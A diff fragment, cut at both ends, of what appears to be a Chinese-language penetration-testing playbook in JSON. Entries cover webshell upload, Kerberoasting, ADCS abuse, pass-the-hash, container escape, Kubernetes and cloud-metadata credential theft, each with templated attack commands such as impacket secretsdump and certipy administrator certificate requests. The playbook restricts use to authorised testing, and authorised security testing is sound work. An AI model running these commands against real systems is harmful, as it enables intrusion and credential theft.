+      "依次测：改扩展名（.php/.jsp/.aspx 及大小写/双扩展名/尾点/分号）、改 Content-Type、保留 PNG 文件头的图片马、.htaccess/.user.ini",
+      "若上传后不能直接访问或解析，测路径穿越文件名（../）与软链接/压缩包解压（Zip Slip）",
+      "仅在授权环境中验证解析结果，记录服务器返回、存储路径与访问时的响应"
+    ],
+    "payloads": [
+      "filename=\"{{PARAM}}.png\" -> filename=\"{{PARAM}}.php\"",
+      "filename=\"{{PARAM}}.phtml\"  with Content-Type: image/png",
+      "filename=\"{{PARAM}}.png.php\"",
+      "GIF89a;<?php /* {{PAYLOAD}} */ ?>",
+      "filename=\"../{{WEBROOT}}/{{PARAM}}.php\""
+    ],
+    "expected_evidence": "上传成功且返回可访问 URL，访问后返回执行结果或回显；或上传的配置文件生效",
+    "failure_signal": "改名/改 MIME/图片马都被重命名或拒收 → 转测仅内网可读的附件 IDOR、或解析器 CVE 与路径穿越",
+    "alternative": "测客户端渲染链（SVG 外链、HTML 上传变存储 XSS）与 ZIP/XML 导入的实体注入",
+    "kill_criteria": "扩展名、MIME、双扩展名、配置文件、路径穿越 5 类均被重命名/拒绝，且附件访问须授权，置 refuted",
+    "references": [
+      {"title": "CWE-434 Unrestricted Upload of File", "url": "https://cwe.mitre.org/data/definitions/434.html"},
+      {"title": "PortSwigger File upload vulnerabilities", "url": "https://portswigger.net/web-security/file-upload"}
+    ]
+  },
+  {
+    "id": "ent.default-creds",
+    "domain": "enterprise-internal",
+    "title": "默认口令与凭据复用（不喷洒）",
+    "lenses": ["cred-reuse", "auth"],
+    "match": ["admin", "login", "console", "tomcat", "weblogic", "jboss", "redis", "mysql", "mssql", "ssh", "rdp", "panel"],
+    "stages": ["assess", "internal"],
+    "vuln_class": "weak-credentials",
+    "mutation_family": "auth-jwt",
+    "exploitability": 90,
+    "impact": "high",
+    "cost": "low",
+    "noise": "low",
+    "statement": "中间件/数据库/管理面板使用默认或已泄露凭据：用少量默认组合或库里已有凭据可登录并取得与产品对应的权限",
+    "entry": "{{ENDPOINT}} 的登录页或协议端口（{{PORT}}）",
+    "precondition": "资产指纹确定为某中间件/数据库/面板，且授权范围明确允许认证测试",
+    "test_steps": [
+      "查指纹与产品官方默认口令表，最多尝试 3–5 组默认凭据，避免锁定",
+      "把本演练已获得的凭据按服务分别复用验证（注意记录来源与是否已验证）",
+      "登录成功后核对真实权限（读配置、版本、用户列表），只有能证明的权限才算成果",
+      "失败记录锁定策略与错误文案，不扩大为口令喷洒"
+    ],
+    "payloads": [
+      "POST {{ENDPOINT}} username=admin&password=admin",
+      "redis-cli -h {{TARGET}} -p 6379 INFO",
+      "mysql -h {{TARGET}} -P 3306 -u root -p{{PASS}}",
+      "ssh {{USER}}@{{TARGET}}"
+    ],
+    "expected_evidence": "登录后返回管理内容/版本/用户信息，或协议内可读配置与数据的原始回显",
+    "failure_signal": "默认组合均失败且出现验证码/锁定 → 停止尝试，转认证绕过或从已拿凭据横向复用",
+    "alternative": "测无认证或弱认证入口：Redis 未授权、JDBC 反序列化、面板路径越权、rememberMe 绕过",
+    "kill_criteria": "指纹匹配且 3–5 组默认口令失败、已有凭据复用失败、出现锁定，置 refuted",
+    "references": [
+      {"title": "OWASP WSTG Testing for Weak Authentication", "url": "https://owasp.org/www-project-web-security-testing-guide/"},
+      {"title": "MITRE ATT&CK Valid Accounts", "url": "https://attack.mitre.org/techniques/T1078/"}
+    ]
+  },
+  {
+    "id": "ent.kerberoast",
+    "domain": "enterprise-internal",
+    "title": "Kerberoasting 与 AS-REP Roasting",
+    "lenses": ["cred-reuse", "ad"],
+    "match": ["domain", "ldap", "kerberos", "active directory", "ad", "spn", "windomain", "ntlm", "88"],
+    "stages": ["internal"],
+    "vuln_class": "ad-credential",
+    "mutation_family": "auth-jwt",
+    "exploitability": 70,
+    "impact": "high",
+    "cost": "low",
+    "noise": "low",
+    "statement": "域内服务账号使用弱口令或未开启预认证：任何域用户可离线请求并破解 SPN 票据/AS-REP，拿到服务账号明文后横向",
+    "entry": "域控 88/389 端口或已下发的域用户凭据",
+    "precondition": "已有一个普通域用户，且可访问 KDC（88 端口）",
+    "test_steps": [
+      "枚举有 SPN 的账号（只读查询）和不需要预认证的账号",
+      "对目标请求 TGS/AS-REP 并在本地离线破解（hashcat -m 13100/-m 18200 等）",
+      "破解成功后验证账号实际权限与可访问的机器，记录票据请求与验证回显",
+      "避免对高价值账号反复请求触发告警，控制速率"
+    ],
+    "payloads": [
+      "impacket-GetUserSPNs {{DOMAIN}}/{{USER}}:{{PASS}} -dc-ip {{DC}} -request",
+      "impacket-GetNPUsers {{DOMAIN}}/ -dc-ip {{DC}} -usersfile users.txt -format hashcat",
+      "hashcat -m 13100 tgs.txt wordlist.txt"
+    ],
+    "expected_evidence": "拿到可用 TGS/AS-REP 哈希并离线破解出明文，随后用该账号成功认证访问某服务",
+    "failure_signal": "无 SPN 或破解不出（长随机口令）→ 转 ACL 滥用、委派与 ADCS 证书路径",
+    "alternative": "枚举 ACL（GenericAll/GenericWrite/WriteDACL）、约束/非约束委派、ADCS ESC1 等不依赖破解的提权路径",
+    "kill_criteria": "已枚举 SPN 与预认证账号且 2 套字典/规则均未破解，且无 ACL 可利用路径，置 refuted",
+    "references": [
+      {"title": "MITRE ATT&CK Kerberoasting", "url": "https://attack.mitre.org/techniques/T1558/003/"},
+      {"title": "MITRE ATT&CK AS-REP Roasting", "url": "https://attack.mitre.org/techniques/T1558/004/"}
+    ]
+  },
+  {
+    "id": "ent.ad-acl",
+    "domain": "enterprise-internal",
+    "title": "AD ACL/委派/ADCS 证书提权",
+    "lenses": ["ad", "privesc"],
+    "match": ["active directory", "domain", "ldap", "adcs", "certificate", "delegation", "bloodhound", "acl"],
+    "stages": ["internal"],
+    "vuln_class": "ad-privesc",
+    "mutation_family": "idor",
+    "exploitability": 50,
+    "impact": "critical",
+    "cost": "medium",
+    "noise": "medium",
+    "statement": "域内低权账号对某些对象拥有 WriteDACL/GenericAll/GenericWrite 或存在可利用的委派/ADCS 模板（ESC1 等），可提权到域管或获得高权票据",
+    "entry": "LDAP（{{DC}}:389/636）与 ADCS Web Enrollment 或证书模板",
+    "precondition": "已获得一个域用户凭据并能查询 LDAP",
+    "test_steps": [
+      "用 BloodHound/Adinfo 采集并查找最短攻击路径（GenericAll、WriteDACL、ForceChangePassword、AllowedToAct 等）",
+      "检查 ADCS 证书模板：是否允许低权用户注册、是否启用 Client Authentication、是否可自定义 SAN（ESC1）",
+      "按最短路径做最小化验证：如重置某服务账号口令、配置 RBCD、或申请一张高权用户证书",
+      "验证最终获得的权限并记录每一步原始命令与对象 DN"
+    ],
+    "payloads": [
+      "certipy find -u {{USER}}@{{DOMAIN}} -p {{PASS}} -dc-ip {{DC}}",
+      "certipy req -u {{USER}}@{{DOMAIN}} -p {{PASS}} -ca {{CA}} -template {{TEMPLATE}} -upn administrator@{{DOMAIN}}",
+      "impacket-getTGT {{DOMAIN}}/administrator -dc-ip {{DC}} -hashes :{{HASH}}"
+    ],
+    "expected_evidence": "成功申请到高权证书/票据或重置口令后能以更高权限访问；附证书、票据与 LDAP/命令回显",
+    "failure_signal": "无 ACL 路径且 ADCS 模板均需审批/禁用 SAN → 转内部主机凭据收集与横向",
+    "alternative": "检查 GPO 写权限、SYSVOL 脚本凭据、机器账号配额（MachineAccountQuota）与 RBCD",
+    "kill_criteria": "BloodHound 无到高价值的边、ADCS 全部 ESC 检查为负，置 refuted",
+    "references": [
+      {"title": "Certified Pre-Owned (ADCS abuse)", "url": "https://posts.specterops.io/certified-pre-owned-d95910965cd2"},
+      {"title": "MITRE ATT&CK Domain Trust Discovery", "url": "https://attack.mitre.org/techniques/T1482/"}
+    ]
+  },
+  {
+    "id": "ent.pth-ticket",
+    "domain": "enterprise-internal",
+    "title": "哈希/票据传递与凭据横向",
+    "lenses": ["lateral", "cred-reuse"],
+    "match": ["ntlm", "smb", "445", "winrm", "wmi", "psexec", "ntds", "lsass", "ticket", "hash"],
+    "stages": ["internal"],
+    "vuln_class": "lateral",
+    "mutation_family": "auth-jwt",
+    "exploitability": 70,
+    "impact": "critical",
+    "cost": "low",
+    "noise": "medium",
+    "statement": "已取得的 NTLM 哈希/TGT/TGS 可直接用于远程认证：Pass-the-Hash 或 Pass-the-Ticket 访问其他主机与域控",
+    "entry": "SMB 445、WinRM 5985、WMI 135 或 RDP 3389（{{TARGET}}）",
+    "precondition": "已从授权测试主机/域内记录中获得哈希或票据，并确认目标可达",
+    "test_steps": [
+      "用已获得哈希/票据对目标做单次认证测试（SMB 列出目录或 WinRM 执行 whoami）",
+      "成功后确认实际权限（本地管理员/域管），再决定是否读取敏感数据或继续横向",
+      "若失败，检查密码已更改、目标要求 Kerberos 或受保护用户；转用票据而不是重试密码",
+      "记录每次认证工具与回显，避免对多台主机无差别喷洒"
+    ],
+    "payloads": [
+      "impacket-psexec {{DOMAIN}}/{{USER}}@{{TARGET}} -hashes {{LM}}:{{NT}}",
+      "impacket-wmiexec {{DOMAIN}}/{{USER}}@{{TARGET}} -hashes {{LM}}:{{NT}}",
+      "evil-winrm -i {{TARGET}} -u {{USER}} -H {{NTHASH}}",
+      "impacket-secretsdump {{DOMAIN}}/{{USER}}@{{TARGET}} -hashes {{LM}}:{{NT}}"
+    ],
+    "expected_evidence": "whoami/目录列表命令成功返回，证明以目标账号身份在目标主机执行",
+    "failure_signal": "认证失败 STATUS_LOGON_FAILURE → 密码轮换或该账号不允许；转用 Kerberos 票据、RDP 或其它已入库凭据",
+    "alternative": "从内存转储/浏览器/配置文件继续收集新凭据，优先寻找域管会话（BloodHound session）",
+    "kill_criteria": "所有已入库哈希在目标协议上均认证失败且无票据可用，置 blocked 并写解锁条件",
+    "references": [
+      {"title": "MITRE ATT&CK Pass the Hash", "url": "https://attack.mitre.org/techniques/T1550/002/"},
+      {"title": "MITRE ATT&CK DCSync", "url": "https://attack.mitre.org/techniques/T1003/006/"}
+    ]
+  },
+  {
+    "id": "ent.redis-db-unauth",
+    "domain": "enterprise-internal",
+    "title": "Redis/数据库未授权与弱口令利用",
+    "lenses": ["cred-reuse", "injection"],
+    "match": ["redis", "6379", "mysql", "3306", "mssql", "1433", "mongodb", "27017", "postgres", "5432", "database"],
+    "stages": ["recon", "vuln-scan", "internal"],
+    "vuln_class": "unauth-service",
+    "mutation_family": "waf-bypass",
+    "exploitability": 90,
+    "impact": "high",
+    "cost": "low",
+    "noise": "low",
+    "statement": "数据库服务暴露且未授权或使用弱口令：可读配置/业务数据，部分场景可写文件、计划任务或 UDF 进一步命令执行",
+    "entry": "{{TARGET}}:{{PORT}}（Redis 6379/MySQL 3306/Postgres 5432/MongoDB 27017 等）",
+    "precondition": "探测到端口开放且指纹匹配数据库协议，授权范围覆盖该资产",
+    "test_steps": [
+      "做只读连接测试：Redis PING/INFO，MySQL/Postgres 空口令或默认口令，MongoDB 无认证 listDatabases",
+      "成功后读取最小必要证据：版本、库名、少量配置（不拖库）；记录原始命令回显",
+      "若 Redis 可写且有授权：检查 CONFIG GET dir/dbfilename 并核对是否存在安全写入路径（仅测试环境）",
+      "有认证失败则停止爆破，转弱口令表与配置泄露路径"
+    ],
+    "payloads": [
+      "redis-cli -h {{TARGET}} -p 6379 INFO",
+      "redis-cli -h {{TARGET}} -p 6379 CONFIG GET dir dbfilename",
+      "mysql -h {{TARGET}} -u root -e 'select version();'",
+      "mongosh mongodb://{{TARGET}}:27017 --eval 'db.adminCommand({listDatabases:1})'"
+    ],
+    "expected_evidence": "未认证/弱口令连接成功并返回版本、库列表或配置；写文件类利用须有回显或新文件可验证",
+    "failure_signal": "要求认证且默认口令失败 → 转从应用配置文件/Actuator/heapdump 获取数据库凭据后复用",
+    "alternative": "从已控应用主机读取连接串与配置文件，再回连数据库；或测数据库自身 CVE（需精确版本）",
+    "kill_criteria": "端口需认证且 3 组默认口令失败、无已有凭据可用，置 refuted",
+    "references": [
+      {"title": "Redis security", "url": "https://redis.io/docs/latest/operate/oss_and_stack/management/security/"},
+      {"title": "MITRE ATT&CK Exploitation of Remote Services", "url": "https://attack.mitre.org/techniques/T1210/"}
+    ]
+  },
+  {
+    "id": "ent.lateral-entry",
+    "domain": "enterprise-internal",
+    "title": "内网横向入口识别（VPN/堡垒机/运维端口/双网卡）",
+    "lenses": ["lateral", "recon"],
+    "match": ["vpn", "fortigate", "fortinet", "citrix", "jumpserver", "ssh", "rdp", "3389", "25055", "8090", "internal", "192.168."],
+    "stages": ["recon", "internal"],
+    "vuln_class": "lateral-entry",
+    "mutation_family": "waf-bypass",
+    "exploitability": 50,
+    "impact": "critical",
+    "cost": "medium",
+    "noise": "low",
+    "statement": "内网存在暴露的运维入口（VPN/堡垒机/远程桌面/管理面板/多网卡主机），是进入内网与横向的最高收益路径",
+    "entry": "内网存活资产的 {{TARGET}}:{{PORT}} 管理面与双网卡主机",
+    "precondition": "已有目标侧入口（shell/隧道/凭据）或内网代理，能访问目标网段",
+    "test_steps": [
+      "从当前立足点只读枚举网段：存活主机、开放管理端口（22/3389/445/5900/443 管理页）、多网卡路由表",
+      "优先指纹识别 VPN/堡垒机/运维平台并按版本匹配公开漏洞或默认口令",
+      "拿到任一主机权限后立即检查第二块网卡/路由/ARP 表，寻找更深网段",
+      "把新发现的主机与入口写入资产库并更新假设，不要停留在一个网段"
+    ],
+    "payloads": [
+      "ipconfig /all；route print；arp -a",
+      "fscan -h {{CIDR}} -np -p 22,445,3389,5900,80,443,8080,8443",
+      "curl -k https://{{TARGET}}/ -I",
+      "ssh {{USER}}@{{TARGET}}"
+    ],
+    "expected_evidence": "新发现的可达内网主机/管理入口、登录成功或版本指纹；多网卡路由的原始回显",
+    "failure_signal": "内网仅单段且只有普通业务端口 → 先在已控主机读配置/凭据，再以同网段应用服务为目标",
+    "alternative": "检查代理配置、历史命令、SSH known_hosts、浏览器/远程桌面记录中的其他管理入口",
+    "kill_criteria": "当前立足点网段 22/3389/445/管理端口枚举完成且无新网段可达，记录范围后置 blocked",
+    "references": [
+      {"title": "MITRE ATT&CK Remote Services", "url": "https://attack.mitre.org/techniques/T1021/"},
+      {"title": "MITRE ATT&CK Network Service Discovery", "url": "https://attack.mitre.org/techniques/T1046/"}
+    ]
+  },
+  {
+    "id": "cloud.oss-bucket",
+    "domain": "cloud-k8s",
+    "title": "对象存储桶匿名读写与配置泄露",
+    "lenses": ["cloud", "config-exposure"],
+    "match": ["s3", "oss", "cos", "obs", "minio", "bucket", "9000", "object", "storage", "cloudfront"],
+    "stages": ["recon", "assess", "vuln-scan"],
+    "vuln_class": "object-storage",
+    "mutation_family": "waf-bypass",
+    "exploitability": 90,
+    "impact": "high",
+    "cost": "low",
+    "noise": "low",
+    "statement": "对象存储桶允许匿名列举、读取或写入：可能泄露备份/配置/凭据，或通过覆盖静态 JS 造成供应链投毒",
+    "entry": "{{ENDPOINT}} 对应的桶域名或 MINIO 端口（{{PORT}}）",
+    "precondition": "已获取桶名或对象存储端点（页面 JS、DNS、证书、目录列表）",
+    "test_steps": [
+      "对桶根做匿名 GET/List（list-type=2、?acl、?policy），记录是否可列举",
+      "抽样读取少量明确非敏感对象确认可读；若可写，仅上传随机命名的证明文件并立即删除（授权范围内）",
+      "检查对象元数据/备份/配置文件名（.env、config、backup、js chunk），不批量下载用户数据",
+      "记录桶归属、可读写方法与证据，区分公开静态资源桶与业务私密桶"
+    ],
+    "payloads": [
+      "GET https://{{BUCKET}}.{{ENDPOINT}}/?list-type=2",
+      "GET https://{{BUCKET}}.{{ENDPOINT}}/?policy",
+      "PUT https://{{BUCKET}}.{{ENDPOINT}}/{{PROOF_FILE}} (随机内容)",
+      "GET http://{{TARGET}}:9000/minio/health/live"
+    ],
+    "expected_evidence": "匿名列举返回 Key 列表，或可读取非公开对象/策略，或 PUT 返回 200 且回读一致",
+    "failure_signal": "AccessDenied 且公开对象仅静态资源 → 转找泄露的 AccessKey/SecretKey（JS、.git、备份文件）或 MinIO 管理端",
+    "alternative": "检查云凭据泄露路径：前端 JS、公开 .env、备份文件、CI 日志；或用已得凭据调用云 API 列桶",
+    "kill_criteria": "桶根、ACL、policy、常见备份对象均 AccessDenied 且无可写路径，置 refuted",
+    "references": [
+      {"title": "OWASP WSTG Testing for Cloud Storage", "url": "https://owasp.org/www-project-web-security-testing-guide/"},
+      {"title": "CWE-284 Improper Access Control", "url": "https://cwe.mitre.org/data/definitions/284.html"}
+    ]
+  },
+  {
+    "id": "cloud.container-escape",
+    "domain": "cloud-k8s",
+    "title": "容器逃逸（特权/挂载/宿主 socket/内核）",
+    "lenses": ["container", "privesc"],
+    "match": ["docker", "container", "privileged", "cgroup", "runc", "kubepods", "containerd", "pod", "socket", "capabilities"],
+    "stages": ["internal", "exploit"],
+    "vuln_class": "container-escape",
+    "mutation_family": "waf-bypass",
+    "exploitability": 50,
+    "impact": "critical",
+    "cost": "medium",
+    "noise": "medium",
+    "statement": "已进入容器且具备特权模式/宿主 docker.sock/敏感挂载/危险 capabilities 或 runc 漏洞：可读取宿主文件、挂载宿主根并逃逸到宿主机",
+    "entry": "已获取命令执行的容器（{{CONTAINER}}）",
+    "precondition": "已在容器内立足，能读取 /proc/self/status 与 mount 信息",
+    "test_steps": [
+      "收集：id、capsh --print、cat /proc/1/status、mount、ls -l /var/run/docker.sock、环境变量",
+      "若 privileged 或挂载了宿主目录，用只读方式验证宿主文件可达（如 /host/etc/hostname）",
+      "若 docker.sock 可写，先列出容器/镜像确认权限，再考虑创建挂载宿主根的特权容器（授权范围内最小操作）",
+      "记录逃逸前后身份/文件路径证据，避免影响宿主业务稳定性"
+    ],
+    "payloads": [
+      "capsh --print",
+      "cat /proc/self/status | grep -i cap",
+      "ls -l /var/run/docker.sock /run/containerd/containerd.sock",
+      "findmnt -o TARGET,SOURCE,FSTYPE",
+      "docker -H unix:///var/run/docker.sock ps"
+    ],
+    "expected_evidence": "能读取宿主文件或通过挂载/宿主 socket 在宿主机执行命令（返回宿主 hostname/文件内容）",
+    "failure_signal": "非特权、无宿主挂载、无 socket 且内核已修补 → 转云元数据/SA token/横向到其它 Pod",
+    "alternative": "读 /var/run/secrets/kubernetes.io/serviceaccount 与云实例元数据，从控制面/K8s API 提权",
+    "kill_criteria": "capabilities 最小、无敏感挂载、无 socket、内核不在已知逃逸 CVE，置 refuted",
+    "references": [
+      {"title": "MITRE ATT&CK Escape to Host", "url": "https://attack.mitre.org/techniques/T1611/"},
+      {"title": "Kubernetes Pod Security Standards", "url": "https://kubernetes.io/docs/concepts/security/pod-security-standards/"}
+    ]
+  },
+  {
+    "id": "cloud.k8s-api",
+    "domain": "cloud-k8s",
+    "title": "Kubernetes API / ServiceAccount / RBAC 提权",
+    "lenses": ["container", "cloud", "privesc"],
+    "match": ["kubernetes", "k8s", "kube", "sa token", "serviceaccount", "kubelet", "10250", "6443", "rbac", "pod"],
+    "stages": ["internal", "exploit"],
+    "vuln_class": "k8s-privesc",
+    "mutation_family": "idor",
+    "exploitability": 70,
+    "impact": "critical",
+    "cost": "low",
+    "noise": "medium",
+    "statement": "Pod 内的 ServiceAccount token 或暴露的 kubelet/API Server 允许越权：可读 Secret、创建特权 Pod 或通过匿名/kubelet 未授权接管集群",
+    "entry": "已控 Pod 的 /var/run/secrets/kubernetes.io/serviceaccount/token、6443 API、kubelet 10250/10255",
+    "precondition": "已在 Pod 内或可达 K8s API，持有 SA token 或无认证端点",
+    "test_steps": [
+      "用 token 调 API：GET /api、/apis、/version 确认可达；用 SelfSubjectRulesReview 或 auth can-i --list 枚举权限",
+      "读 Secrets（若 RBAC 允许）找云凭据/数据库口令/其它 token；检查是否可以 create pods/exec/get nodes",
+      "若可创建 Pod，使用最小化配置验证是否能挂载宿主路径/使用高权 SA（仅在授权测试命名空间）",
+      "测 kubelet 10250/10255 与匿名 API；记录版本与响应",
+      "所有发现对应到具体 namespace 与资源对象"
+    ],
+    "payloads": [
+      "TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token); curl -k -H \"Authorization: Bearer $TOKEN\" https://kubernetes.default.svc/api",
+      "kubectl auth can-i --list --token=$TOKEN",
+      "curl -k https://{{NODE}}:10250/pods",
+      "curl -k https://{{NODE}}:10250/run/{{NAMESPACE}}/{{POD}}/{{CONTAINER}} -d 'cmd=id'"
+    ],
+    "expected_evidence": "API 返回 Secret 列表/内容、成功创建资源、kubelet 返回 Pod 列表或 exec 回显",
+    "failure_signal": "SA 仅最小权限且 kubelet 需认证 → 转容器逃逸、云 metadata、Pod 内横向到其它服务账号",
+    "alternative": "搜索 Pod 环境变量与 ConfigMap 中的云 AK/SK 或数据库连接串，转攻控制面或 CI",
+    "kill_criteria": "SA 权限只读最小、API/kubelet 均需认证且无元数据凭据，置 refuted",
+    "references": [
+      {"title": "Kubernetes Service Accounts", "url": "https://kubernetes.io/docs/tasks/configure-pod-container/configure-service-account/"},
+      {"title": "MITRE ATT&CK Deploy Container", "url": "https://attack.mitre.org/techniques/T1610/"}
+    ]
+  },
+  {
+    "id": "cloud.metadata",
+    "domain": "cloud-k8s",
+    "title": "云实例元数据 API 凭据窃取",
+    "lenses": ["cloud", "ssrf"],
+    "match": ["aws", "aliyun", "aliyuncs", "tencent", "metadata", "169.254.169.254", "100.100.100.200", "ecs", "ec2", "instance role", "sts"],
+    "stages": ["internal", "exploit"],
+    "vuln_class": "cloud-metadata",
+    "mutation_family": "ssrf",
+    "exploitability": 70,
+    "impact": "critical",
+    "cost": "low",
+    "noise": "medium",
+    "statement": "云主机或 Pod 可访问实例元数据服务：SSRF 或已控命令执行可读取临时凭据（或 IMDSv2 token）并接管云资源",
+    "entry": "目标侧 SSRF 或已控主机上的 HTTP 请求 {{TARGET}}",
+    "precondition": "已确认运行在云环境（云厂商 DNS/网段/文档）且目标侧可发起 HTTP 请求",
+    "test_steps": [
+      "探测各云元数据根路径：169.254.169.254/latest/meta-data/、100.100.100.200/latest/meta-data/、metadata.tencentyun.com 等",
+      "对 IMDSv2（AWS）先 PUT /latest/api/token 取 token，再带 X-aws-ec2-metadata-token 读 iam/security-credentials/{{ROLE}}",
+      "拿到临时 AccessKey/SecretKey/Token 后，仅用只读调用（sts get-caller-identity、list buckets）确认权限，不批量操作资源",
+      "记录云厂商、角色名、权限范围与原始元数据回显"
+    ],
+    "payloads": [
+      "curl -s http://169.254.169.254/latest/meta-data/",
+      "curl -s -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 21600'",
+      "curl -s http://100.100.100.200/latest/meta-data/ram/security-credentials/",
+      "curl -s http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/"
+    ],
+    "expected_evidence": "元数据路径返回角色名与临时凭据，随后只读云 API 调用成功（get-caller-identity 返回账号/ARN）",
+    "failure_signal": "169.254.169.254 超时或 401/403（IMDSv2 强制）→ 从环境变量、配置文件、K8s Secret 寻找云凭据",
+    "alternative": "从应用配置文件、环境变量、CI/CD 日志与容器镜像层中找 AK/SK；或通过 Pod 身份/Workload Identity",
+    "kill_criteria": "元数据端点不可达、IMDSv2 强制且无其它凭据文件，置 refuted",
+    "references": [
+      {"title": "AWS EC2 Instance Metadata Service", "url": "https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/instance-metadata-service.html"},
+      {"title": "MITRE ATT&CK Cloud Instance Metadata API", "url": "https://attack.mitre.org/techniques/T1552/005/"}
+    ]
+  },
+  {
+    "id": "cloud.cicd-secrets",
+    "domain": "cloud-k8s",
+    "title": "CI/CD 凭据、日志与配置泄露",
+    "lenses": ["supply-chain", "config-exposure"],
+    "match": ["github", "gitlab", "jenkins", "actions", "ci", "runner", "pipeline", "workflow", "gitlab-ci", "dockerfile"],
+    "stages": ["recon", "assess", "vuln-scan"],
+    "vuln_class": "ci-secrets",
+    "mutation_family": "waf-bypass",
+    "exploitability": 50,
+    "impact": "critical",
+    "cost": "medium",
+    "noise": "low",
+    "statement": "CI/CD 配置或日志暴露凭据或可被低权用户篡改：读取 Jenkins 凭据/构建日志、GitHub Actions 环境变量、或朝未保护分支提交注入 workflow 可控制构建与生产",
+    "entry": "仓库 .github/workflows、Jenkins 项目与构建日志、GitLab CI 变量、公开的 .git 目录",
+    "precondition": "已发现公开仓库/CI 实例或拿到可读权限的账号",
+    "test_steps": [
+      "枚举公开仓库的 workflow、Dockerfile、.env.example、历史 commit 中的密钥（只做读取与证据记录）",
+      "检查 Jenkins/GitLab 实例是否匿名可读构建日志与凭据 id；测低权账号对项目配置的写权限",
+      "评估是否有不受保护的分支/标签可由低权用户触发 workflow 从而读取 secrets",
+      "仅在授权测试仓库验证一次最小化凭据回显，不污染真实流水线"
+    ],
+    "payloads": [
+      "GET /jenkins/job/{{JOB}}/{{BUILD}}/consoleText",
+      "GET /jenkins/credentials/store/system/domain/_/api/json",
+      "POST /api/v4/projects/{{PROJECT_ID}}/variables",
+      "git log -p --all -S 'PASSWORD'",
+      "gh secret list -R {{OWNER}}/{{REPO}}"
+    ],
+    "expected_evidence": "构建日志/配置返回真实凭据或可读云 AK；低权用户成功修改 pipeline 或读取受保护变量",
+    "failure_signal": "CI 实例需要认证且公开仓库无 secret 泄露 → 转供应链：检查依赖 typosquatting/不可信仓库或公开的 npm/PyPI 包",
+    "alternative": "检查 GitHub Actions pull_request_target、自托管 runner 与可被劫持的第三方 action 版本",
+    "kill_criteria": "CI 匿名/低权无可读凭据、无分支写权限、仓库历史无密钥，置 refuted",
+    "references": [
+      {"title": "GitHub Actions security hardening", "url": "https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions"},
+      {"title": "MITRE ATT&CK Supply Chain Compromise", "url": "https://attack.mitre.org/techniques/T1195/"}
+    ]
+  },
+  {
+    "id": "cloud.supply-chain",
+    "domain": "cloud-k8s",
+    "title": "依赖/供应链投毒与构建产物替换",
+    "lenses": ["supply-chain", "cloud"],
+    "match": ["npm", "pypi", "package.json", "requirements.txt", "dependency", "typosquat", "registry", "cdn", "artifact"],
+    "stages": ["recon", "assess"],
+    "vuln_class": "supply-chain",
+    "mutation_family": "waf-bypass",
+    "exploitability": 30,
+    "impact": "critical",
+    "cost": "high",
+    "noise": "medium",
+    "statement": "目标依赖链可被控制：内部/公开包版本被劫持、依赖混淆或构建产物未校验，可在构建或运行时进入目标信任边界",
+    "entry": "package.json / requirements.txt / 镜像标签 / 私有 registry / CI 构建脚本",
+    "precondition": "有仓库或构建配置的读权限，且授权范围包含供应链测试（不污染公共生态）",
+    "test_steps": [
+      "列出直接依赖与锁定版本、registry 配置（.npmrc、pip.conf）和内部包命名空间",
+      "检查是否存在未发布的内部包名在公共 registry 可抢注、或依赖版本范围过宽",
+      "检查构建脚本（preinstall/postinstall）是否从不可信地址下载产物且未校验哈希",
+      "只在自建测试仓库与本地 registry 验证投毒可行性，不向公共生态发布恶意包"
+    ],
+    "payloads": [
+      "npm view {{PACKAGE}} versions dist.tarball",
+      "cat .npmrc；cat pip.conf",
+      "grep -R 'postinstall\\|preinstall\\|curl\\|wget' package.json",
+      "检查 Dockerfile FROM 是否使用可变 tag 或未固定 digest"
+    ],
+    "expected_evidence": "确认可抢注内部包名或构建拉取不可信源且缺失校验；在隔离环境验证构建执行了受控脚本",
+    "failure_signal": "依赖锁文件固定哈希、registry 私有且仅允许白名单、无可控入口 → 转其它云/网络面",
+    "alternative": "寻找 CI 中的第三方 action 未固定 SHA、缓存投毒或制品库权限缺失",
+    "kill_criteria": "依赖全部锁定且私有、无抢注命名空间、构建无可控输入，置 refuted",
+    "references": [
+      {"title": "MITRE ATT&CK Supply Chain Compromise", "url": "https://attack.mitre.org/techniques/T1195/"},
+      {"title": "OWASP Top 10 A06:2021 Vulnerable and Outdated Components", "url": "https://owasp.org/Top10/A06_2021-Vulnerable_and_Outdated_Components/"}
+    ]
+  },
+  {
+    "id": "mobile.wxapkg",
+    "domain": "mobile-client",
+    "title": "微信小程序包解包与源码/接口还原",
+    "lenses": ["client", "recon"],
+    "match": ["miniprogram", "wxapkg", "weapp", "小程序", "app.json", "wxml", "appservice.js"],
+    "stages": ["recon", "assess"],
+    "vuln_class": "client-recon",
+    "mutation_family": "waf-bypass",
+    "exploitability": 90,
+    "impact": "medium",
+    "cost": "low",
+    "noise": "low",
+    "statement": "小程序分包/主包可被还原：front-end 源码暴露隐藏接口、密钥、AppID、测试环境域名与云开发配置，成为后续攻击面入口",
+    "entry": "从缓存目录或 .wxapkg 包恢复的 {{PATH}}",
+    "precondition": "已获取目标小程序包（授权测试设备缓存或公开下载）",
+    "test_steps": [
+      "定位并解包 .wxapkg，还原 app-service.js、页面 JS/JSON 与配置",
+      "全局搜索域名、/api 路径、appid、secret、AK/SK、云函数名、环境 ID 与签名算法",
+      "把发现的接口按业务域整理，优先测试越权、未授权与硬编码凭据",
+      "不在客户端注入或篡改线上包，仅做静态分析记录"
+    ],
+    "payloads": [
+      "wxapkg unpack {{FILE}}.wxapkg -o unpacked/",
+      "grep -RInE 'https?://|secret|password|appid|envId|Authorization' unpacked/",
+      "node prettier --write unpacked/app-service.js"
+    ],
+    "expected_evidence": "还原出可读源码，包含未公开接口路径、环境域名或硬编码密钥（证据脱敏）",
+    "failure_signal": "包加密或仅含壳 → 转动态抓包/小程序调试工具与 H5 页面静态资源分析",
+    "alternative": "抓包分析小程序请求，关注签名参数、未公开 API 与云函数调用",
+    "kill_criteria": "包无法获取或还原且无可读 JS/配置，置 blocked 并写获取条件",
+    "references": [
+      {"title": "OWASP MASTG", "url": "https://mas.owasp.org/MASTG/"},
+      {"title": "WeChat Mini Program security guide", "url": "https://developers.weixin.qq.com/miniprogram/dev/framework/security.html"}
+    ]
+  },
+  {
+    "id": "mobile.hardcoded-keys",
+    "domain": "mobile-client",
